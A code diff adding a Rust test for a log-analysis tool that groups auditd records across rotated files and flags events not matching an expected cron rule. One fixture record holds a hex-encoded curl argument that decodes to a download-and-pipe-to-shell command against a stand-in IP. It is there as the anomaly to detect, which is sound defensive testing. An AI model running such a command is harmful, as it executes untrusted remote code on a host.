@@ -264,3 +264,78 @@ fn help_lists_and_prints_topics() {
 
     assert!(!output.status.success(), "{output:?}");
 }
+
+#[test]
+fn run_groups_audit_records_across_rotated_files() {
+    let dir = TempDir::new().unwrap();
+    write(
+        &dir,
+        "sources/audit.toml",
+        "source_type = \"auditd\"\n\n[config]\nfile_pattern = \"audit/audit.log*\"\n",
+    );
+    write(
+        &dir,
+        "expected/cron.toml",
+        "id = \"cron-exec\"\n\
+         source = \"audit\"\n\
+         reason = \"Scheduled jobs\"\n\
+         [field.SYSCALL]\n\
+         syscall = '59'\n\
+         uid = '0'\n\
+         exe = '/usr/sbin/cron'\n\
+         key = 'exec'\n\
+         [field.EXECVE]\n\
+         argc = '1'\n\
+         a0 = '(?P<command>cron)'\n",
+    );
+    // The first event is split between the rotated file and the current one
+    write(
+        &dir,
+        "audit/audit.log.1",
+        "type=SYSCALL msg=audit(1796519821.243:100): syscall=59 pid=7 uid=0 \
+         exe=\"/usr/sbin/cron\" key=\"exec\"\n",
+    );
+    write(
+        &dir,
+        "audit/audit.log",
+        "type=EXECVE msg=audit(1796519821.243:100): argc=1 a0=\"cron\"\n\
+         type=EOE msg=audit(1796519821.243:100): \n\
+         type=SYSCALL msg=audit(1796519822.001:101): syscall=59 pid=8 uid=1000 \
+         exe=\"/usr/bin/curl\" key=\"exec\"\n\
+         type=EXECVE msg=audit(1796519822.001:101): argc=2 a0=\"curl\" \
+         a1=687474703A2F2F3230332E302E3131332E392F78207C207368\n\
+         type=EOE msg=audit(1796519822.001:101): \n",
+    );
+    let rotated = fs::File::options()
+        .write(true)
+        .open(dir.path().join("audit/audit.log.1"))
+        .unwrap();
+    rotated
+        .set_modified(std::time::SystemTime::now() - std::time::Duration::from_secs(3600))
+        .unwrap();
+
+    let output = logsaw(&dir, &["run"]);
+
+    assert!(output.status.success(), "{output:?}");
+    assert_eq!(
+        fs::read_to_string(dir.path().join("output/output.txt")).unwrap(),
+        "=== audit: unexpected events ===\n\
+         event\n\
+         \x20 time [metadata]: 2026-12-06T01:17:02.001Z\n\
+         \x20 serial [metadata]: 101\n\
+         \x20 path [metadata]: audit/audit.log\n\
+         \x20 SYSCALL.pid [metadata]: 8\n\
+         \x20 SYSCALL.syscall: 59\n\
+         \x20 SYSCALL.uid: 1000\n\
+         \x20 SYSCALL.exe: /usr/bin/curl\n\
+         \x20 SYSCALL.key: exec\n\
+         \x20 EXECVE.argc: 2\n\
+         \x20 EXECVE.a0: curl\n\
+         \x20 EXECVE.a1: http://203.0.113.9/x | sh\n\
+         \n\
+         === Summary ===\n\
+         audit: 2 events, 1 unexpected\n\
+         \x20 cron-exec: 1 event\n\
+         \x20   command: cron (1)\n"
+    );
+}
